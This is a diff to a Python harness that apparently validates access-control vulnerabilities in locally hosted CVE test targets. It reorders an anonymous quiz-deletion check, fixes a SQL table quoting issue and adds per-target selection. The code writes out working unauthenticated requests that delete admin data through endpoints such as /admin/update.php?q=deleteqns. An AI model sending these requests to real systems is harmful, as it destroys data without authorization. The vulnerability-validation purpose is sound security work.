@@ -131,27 +131,6 @@ def validate_40480() -> list[dict[str, object]]:
     target = "CVE_2024_40480"
     results: list[dict[str, object]] = []
 
-    quiz_id = BASE.database_query(target, "SELECT eid FROM quiz LIMIT 1")
-    before_quiz = int(BASE.database_query(target, f"SELECT COUNT(*) FROM quiz WHERE eid='{quiz_id}'"))
-    delete_status, _ = BASE.anonymous_request(
-        f"http://localhost:8088/admin/update.php?q=deleteqns&eid={quiz_id}"
-    )
-    after_quiz = int(BASE.database_query(target, f"SELECT COUNT(*) FROM quiz WHERE eid='{quiz_id}'"))
-    delete_verified = before_quiz == 1 and after_quiz == 0
-    results.append(
-        result_record(
-            target,
-            1,
-            status="clean_verified_additional_bfla" if delete_verified else "effect_not_observed",
-            verified=delete_verified,
-            actor="Anonymous",
-            operation="GET /admin/update.php?q=deleteqns&eid=<quiz_id>",
-            permission_basis="The endpoint performs an administrator quiz-deletion operation; the request used no session.",
-            effect="seeded quiz and related rows deleted" if delete_verified else "expected quiz deletion was not observed",
-            http_status=delete_status,
-        )
-    )
-
     for candidate_number, eid in ((3, "60757d1f42fb5"), (4, "60a1f6631511c6e")):
         before = int(BASE.database_query(target, f"SELECT COUNT(*) FROM history WHERE email='' AND eid='{eid}'"))
         status, _ = BASE.anonymous_request(
@@ -173,6 +152,28 @@ def validate_40480() -> list[dict[str, object]]:
                 http_status=status,
             )
         )
+
+    quiz_id = BASE.database_query(target, "SELECT eid FROM quiz LIMIT 1")
+    before_quiz = int(BASE.database_query(target, f"SELECT COUNT(*) FROM quiz WHERE eid='{quiz_id}'"))
+    delete_status, _ = BASE.anonymous_request(
+        f"http://localhost:8088/admin/update.php?q=deleteqns&eid={quiz_id}"
+    )
+    after_quiz = int(BASE.database_query(target, f"SELECT COUNT(*) FROM quiz WHERE eid='{quiz_id}'"))
+    delete_verified = before_quiz == 1 and after_quiz == 0
+    results.insert(
+        0,
+        result_record(
+            target,
+            1,
+            status="clean_verified_additional_bfla" if delete_verified else "effect_not_observed",
+            verified=delete_verified,
+            actor="Anonymous",
+            operation="GET /admin/update.php?q=deleteqns&eid=<quiz_id>",
+            permission_basis="The endpoint performs an administrator quiz-deletion operation; the request used no session.",
+            effect="seeded quiz and related rows deleted" if delete_verified else "expected quiz deletion was not observed",
+            http_status=delete_status,
+        ),
+    )
     return results
 
 
@@ -218,12 +219,12 @@ def validate_0802() -> list[dict[str, object]]:
     playwright, browser, salary_context = BASE.browser_context()
     try:
         salary_logged_in = login_0802(salary_context, "hitesh@gmail.com")
-        before_role = BASE.database_query(target, "SELECT delete_status FROM groups WHERE id=2")
+        before_role = BASE.database_query(target, "SELECT delete_status FROM `groups` WHERE id=2")
         role_response = salary_context.request.post(
             "http://localhost:8088/admin/Operation/Role.php", form={"del_id": "2"}
         )
         role_status = role_response.status
-        after_role = BASE.database_query(target, "SELECT delete_status FROM groups WHERE id=2")
+        after_role = BASE.database_query(target, "SELECT delete_status FROM `groups` WHERE id=2")
         before_borrow = BASE.database_query(target, "SELECT delete_status FROM borrow WHERE id=5")
         borrow_response = salary_context.request.post(
             "http://localhost:8088/admin/Operation/borrow.php", form={"del_id": "5"}
@@ -381,7 +382,8 @@ TARGET_VALIDATORS = [
 
 def main() -> int:
     parser = argparse.ArgumentParser()
-    parser.parse_args()
+    parser.add_argument("--target", choices=[target for target, _ in TARGET_VALIDATORS])
+    args = parser.parse_args()
     timestamp = time.strftime("%Y%m%dT%H%M%SZ", time.gmtime())
     run_dir = BASE.RUN_ROOT / f"additional-alert-validation-{timestamp}"
     run_dir.mkdir(parents=True, exist_ok=False)
@@ -390,7 +392,12 @@ def main() -> int:
     active_target: str | None = None
     BASE.stop_target("CVE_2025_0802")
     try:
-        for index, (target, validator) in enumerate(TARGET_VALIDATORS, start=1):
+        selected_validators = [
+            (target, validator)
+            for target, validator in TARGET_VALIDATORS
+            if args.target is None or target == args.target
+        ]
+        for index, (target, validator) in enumerate(selected_validators, start=1):
             try:
                 for cleanup_target, _ in TARGET_VALIDATORS:
                     BASE.stop_target(cleanup_target)
@@ -433,7 +440,16 @@ def main() -> int:
     (run_dir / "summary.json").write_text(json.dumps(summary, indent=2, sort_keys=True) + "\n")
     BASE.run(["chmod", "-R", "g+rwX", str(run_dir)], check=False)
     print(json.dumps(summary, indent=2, sort_keys=True))
-    return 0 if len(results) == 14 else 2
+    expected_counts = {
+        "CVE_2023_46449": 5,
+        "CVE_2024_40480": 3,
+        "CVE_2024_9082": 1,
+        "CVE_2025_0802": 3,
+        "CVE_2025_0843": 1,
+        "CVE_2025_3537": 1,
+    }
+    expected_total = sum(expected_counts[target] for target, _ in selected_validators)
+    return 0 if len(results) == expected_total else 2
 
 
 if __name__ == "__main__":
